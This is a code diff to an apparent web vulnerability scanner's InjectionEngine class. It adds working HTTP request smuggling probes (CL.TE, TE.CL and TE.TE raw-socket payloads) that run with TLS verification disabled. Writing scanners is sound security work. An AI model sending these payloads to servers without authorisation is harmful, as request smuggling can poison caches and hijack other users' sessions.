@@ -765,28 +765,102 @@ class InjectionEngine:
         findings = []
         try:
             parsed = urlparse(url)
-            host = parsed.netloc
-            port = 443 if parsed.scheme == 'https' else 80
-            import socket as _sock
-            s = _sock.socket()
-            s.settimeout(5)
-            s.connect((host.split(':')[0], port))
-            if parsed.scheme == 'https':
-                import ssl as _ssl
-                s = _ssl.wrap_socket(s)
-            sneak_methods = ['POST', 'GET', 'PUT']
-            for method in sneak_methods:
-                payload = f'{method} / HTTP/1.1\r\nHost: {host}\r\nContent-Length: 5\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nG'
-                s.send(payload.encode())
-                try: resp = s.recv(4096).decode(errors='ignore')
-                except: resp = ''
-                if 'chunked' in resp.lower() and 'content-length' in resp.lower():
-                    findings.append({'type':'HTTP Request Smuggling (CL.TE)','url':url,
-                        'payload':'CL.TE conflict detection','evidence':'Server accepts conflicting CL/TE',
-                        'confidence':'medium'})
-                    break
+            host = parsed.netloc.split(':')[0]
+            port = parsed.port or (443 if parsed.scheme == 'https' else 80)
+            import socket as _sock, ssl as _ssl
+
+            def _connect():
+                s = _sock.socket()
+                s.settimeout(6)
+                s.connect((host, port))
+                if parsed.scheme == 'https':
+                    ctx = _ssl.create_default_context()
+                    ctx.check_hostname = False
+                    ctx.verify_mode = _ssl.CERT_NONE
+                    s = ctx.wrap_socket(s, server_hostname=host)
+                return s
+
+            # CL.TE: Front-end uses Content-Length, back-end uses Transfer-Encoding
+            s = _connect()
+            payload_cl_te = (
+                f'POST / HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'Content-Length: 44\r\n'
+                f'Transfer-Encoding: chunked\r\n'
+                f'\r\n'
+                f'0\r\n'
+                f'\r\n'
+                f'GET /404 HTTP/1.1\r\n'
+                f'X-Ignore: X'
+            )
+            s.send(payload_cl_te.encode())
+            resp = s.recv(4096).decode(errors='ignore')
             s.close()
-        except: pass
+
+            if '404' in resp or 'Not Found' in resp:
+                findings.append({
+                    'type': 'HTTP Request Smuggling (CL.TE)',
+                    'url': url,
+                    'payload': 'CL.TE: CL=44, TE=chunked with smuggled GET /404',
+                    'evidence': 'Smuggled request triggered 404 response (CL.TE variant)',
+                    'confidence': 'high',
+                })
+
+            # TE.CL: Front-end uses Transfer-Encoding, back-end uses Content-Length
+            s = _connect()
+            payload_te_cl = (
+                f'POST / HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'Content-Length: 3\r\n'
+                f'Transfer-Encoding: chunked\r\n'
+                f'\r\n'
+                f'8\r\n'
+                f'GET /404\r\n'
+                f'0\r\n'
+                f'\r\n'
+            )
+            s.send(payload_te_cl.encode())
+            resp = s.recv(4096).decode(errors='ignore')
+            s.close()
+
+            if '404' in resp or 'Not Found' in resp:
+                findings.append({
+                    'type': 'HTTP Request Smuggling (TE.CL)',
+                    'url': url,
+                    'payload': 'TE.CL: CL=3, TE=chunked with smuggled GET /404 in chunk body',
+                    'evidence': 'Smuggled request triggered 404 response (TE.CL variant)',
+                    'confidence': 'high',
+                })
+
+            # TE.TE: Both use TE but with obfuscated header
+            s = _connect()
+            payload_te_te = (
+                f'POST / HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'Transfer-Encoding: chunked\r\n'
+                f'Transfer-Encoding: identity\r\n'
+                f'\r\n'
+                f'0\r\n'
+                f'\r\n'
+                f'GET /404 HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'\r\n'
+            )
+            s.send(payload_te_te.encode())
+            resp = s.recv(4096).decode(errors='ignore')
+            s.close()
+
+            if '404' in resp or 'Not Found' in resp:
+                findings.append({
+                    'type': 'HTTP Request Smuggling (TE.TE)',
+                    'url': url,
+                    'payload': 'TE.TE: Duplicate Transfer-Encoding headers with smuggled GET /404',
+                    'evidence': 'Smuggled request triggered 404 response (TE.TE variant)',
+                    'confidence': 'high',
+                })
+
+        except Exception as e:
+            pass
         return findings
 
     def test_crlf(self, url: str, params: list) -> list:
